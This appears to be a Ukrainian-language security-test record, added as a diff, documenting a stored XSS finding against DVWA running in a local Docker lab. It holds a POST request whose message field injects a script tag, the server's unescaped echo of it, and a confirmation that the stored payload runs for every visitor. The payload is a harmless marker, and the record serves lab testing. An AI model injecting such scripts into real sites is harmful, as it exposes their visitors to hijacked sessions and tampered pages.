@@ -1,0 +1,18 @@
+# В5. Збережений XSS (CWE-79, OWASP A03:2021) — /vulnerabilities/xss_s
+# Ціль: http://127.0.0.1:8080 (стенд Docker Compose, сервіс dvwa, Apache/www-data). Дані синтетичні.
+
+=== ЗАПИТ ===
+POST /vulnerabilities/xss_s/ (mtxMessage=<script>document.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS5 FIRED</h1>')</script>), далі GET /vulnerabilities/xss_s/
+
+=== ВІДПОВІДЬ СЕРВЕРА (код 200), фрагмент ===
+ocument.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS5 FIRED</h1>')</script><br /></div>
+
+	<br />
+
+	<h2>More Information</h2>
+	<ul>
+		<li><a href="https://owasp.org/www-community/attacks/xss" target="_blank">https://owasp.org/www-community/attacks/xss</a></li>
+		<li><a href="https://owasp.org/www-co
+
+=== ОЗНАКА ЕКСПЛУАТАЦІЇ ===
+Навантаження збережено в БД і повертається кожному відвідувачу без екранування (знайдено дослівно: True), виконуючись у браузері.
